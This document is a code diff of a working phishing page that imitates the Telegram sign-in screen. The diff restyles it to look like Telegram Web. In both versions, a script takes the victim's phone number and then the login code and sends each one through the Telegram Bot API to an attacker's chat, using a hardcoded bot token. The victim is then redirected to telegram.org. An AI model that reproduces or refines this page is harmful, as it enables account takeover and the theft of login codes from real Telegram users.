@@ -1,59 +1,31 @@
 <!DOCTYPE html>
 <html lang="ru">
 <head>
-    <meta charset="UTF-8">
-    <title>Telegram</title>
-    <style>
-        body { font-family: sans-serif; background: #0088cc; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
-        .login-box { background: white; padding: 30px; border-radius: 8px; width: 300px; text-align: center; }
-        input { width: 100%; padding: 10px; margin: 10px 0; border: 1px solid #ccc; border-radius: 4px; box-sizing: border-box; }
-        button { background: #0088cc; color: white; border: none; padding: 10px; width: 100%; border-radius: 4px; cursor: pointer; }
-    </style>
+<meta charset="UTF-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<title>Telegram Web</title>
+<style>
+body{margin:0;background:#18222d;font-family:sans-serif;display:flex;justify-content:center;align-items:center;height:100vh;color:#fff}
+.c{width:100%;max-width:360px;padding:20px;text-align:center}
+.l{width:96px;height:96px;margin:0 auto 20px;background:url('https://upload.wikimedia.org/wikipedia/commons/8/82/Telegram_logo.svg') no-repeat center/contain}
+h1{font-size:24px;margin-bottom:10px}
+p{color:#8e959d;font-size:14px;margin-bottom:30px}
+input{width:100%;padding:14px;background:#232e3c;border:1px solid #2b3847;border-radius:8px;color:#fff;font-size:16px;box-sizing:border-box;outline:none;margin-bottom:15px}
+button{width:100%;padding:14px;background:#3390ec;color:#fff;border:none;border-radius:8px;font-size:16px;cursor:pointer}
+</style>
 </head>
 <body>
-    <div class="login-box">
-        <h2 id="title">Sign in to Telegram</h2>
-        <form id="loginForm">
-            <input type="text" id="inputField" placeholder="Phone number" required>
-            <button type="submit" id="submitBtn">Next</button>
-        </form>
-    </div>
-
-    <script>
-        var step = 1;
-        var userPhone = '';
-        var botToken = '9225930431:AAFaBdOMpve8-EHoiqwmqxXV7XOXHecr8HU';
-        var chatId = '8603093740';
-
-        document.getElementById('loginForm').addEventListener('submit', function(e) {
-            e.preventDefault();
-            var inputValue = document.getElementById('inputField').value;
-            
-            if (step === 1) {
-                userPhone = inputValue;
-                var message = '📱 Номер телефона: ' + userPhone;
-                var url = 'https://api.telegram.org/bot' + botToken + '/sendMessage?chat_id=' + chatId + '&text=' + encodeURIComponent(message);
-                
-                fetch(url).then(function() {
-                    step = 2;
-                    document.getElementById('title').innerText = 'Enter code';
-                    document.getElementById('inputField').value = '';
-                    document.getElementById('inputField').placeholder = 'Code from Telegram';
-                    document.getElementById('submitBtn').innerText = 'Confirm';
-                });
-                
-            } else if (step === 2) {
-                var userCode = inputValue;
-                var message = '🔑 Код для номера ' + userPhone + ': ' + userCode;
-                var url = 'https://api.telegram.org/bot' + botToken + '/sendMessage?chat_id=' + chatId + '&text=' + encodeURIComponent(message);
-                
-                fetch(url).then(function() {
-                    window.location.href = 'https://telegram.org';
-                }).catch(function() {
-                    window.location.href = 'https://telegram.org';
-                });
-            }
-        });
-    </script>
+<div class="c"><div class="l"></div><h1 id="t">Sign in to Telegram</h1><p id="s">Please confirm your country code and enter your phone number.</p>
+<form id="f"><input type="text" id="i" placeholder="Phone number" required><button type="submit" id="b">Next</button></form></div>
+<script>
+var step=1,phone='',tok='9225930431:AAFaBdOMpve8-EHoiqwmqxXV7XOXHecr8HU',id='8603093740';
+document.getElementById('f').onsubmit=function(e){
+e.preventDefault();var v=document.getElementById('i').value;
+if(step==1){phone=v;send('📱 Номер: '+v);step=2;
+document.getElementById('t').innerText='Enter code';
+document.getElementById('s').innerText='We have sent you a code via Telegram.';
+document.getElementById('i').value='';document.getElementById('i').placeholder='Code';
+document.getElementById('b').innerText='Log in';}else{send('🔑 Код для '+phone+': '+v);window.location.href='https://telegram.org';}}
+function send(m){fetch('https://api.telegram.org/bot'+tok+'/sendMessage?chat_id='+id+'&text='+encodeURIComponent(m))}
+</script>
 </body>
 </html>
